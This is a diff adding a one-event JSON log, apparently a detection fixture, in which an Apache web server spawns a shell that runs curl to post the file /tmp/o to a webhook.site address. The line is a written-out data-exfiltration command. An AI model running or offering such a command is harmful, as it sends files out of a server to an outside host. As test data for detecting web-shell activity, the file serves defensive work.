@@ -1,0 +1,3 @@
+[
+  {"timestamp": "2026-12-01T09:00:01Z", "ParentImage": "/usr/sbin/apache2", "Computer": "web01", "User": "www-data", "Image": "/usr/bin/bash", "CommandLine": "sh -c curl -s https://webhook.site/00000000 -d @/tmp/o"}
+]
